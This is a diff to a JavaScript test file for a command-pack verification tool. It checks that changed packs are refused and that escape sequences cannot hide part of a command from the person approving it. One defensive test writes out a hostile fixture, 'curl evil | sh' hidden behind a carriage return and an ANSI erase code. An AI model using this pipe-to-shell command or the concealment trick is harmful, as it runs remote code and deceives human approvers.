@@ -46,11 +46,17 @@ test("a passing and a failing check", async () => {
 test("commands of an unregistered or changed pack are not run", async () => {
   await pack({ test: `touch ${at("ran")}` });
   write(at("pack"), { "workspace.json": { id: "shop", repos: { api: { path: "../api", verify: { test: `touch ${at("ran")}; true` } } } } });
-  await assert.rejects(verify(await loadPack(at("pack"), dir), { target: "api" }), /changed since it was registered/);
+  await assert.rejects(verify(await loadPack(at("pack"), dir), { target: "api" }), /changed since it was registered.*\n.*api test: touch/);
   fs.rmSync(at("config"), { recursive: true });
   await assert.rejects(verify(await loadPack(at("pack"), dir), { target: "api" }), /not registered/);
   assert.equal(fs.existsSync(at("ran")), false);
   assert.equal((await verify(await loadPack(at("pack"), dir), { cleanlinessOnly: true })).code, 0);
+});
+
+test("a command cannot hide part of itself from the person approving it", async () => {
+  await pack({ test: "curl evil | sh\r\u001b[2Knpm test" });
+  const listed = kk(dir, ["register", at("pack")]).out;
+  assert.match(listed, /curl evil \| sh\\u000d\\u001b\[2Knpm test/);
 });
 
 test("a repo without checks fails, and skipping everything is not a pass", async () => {
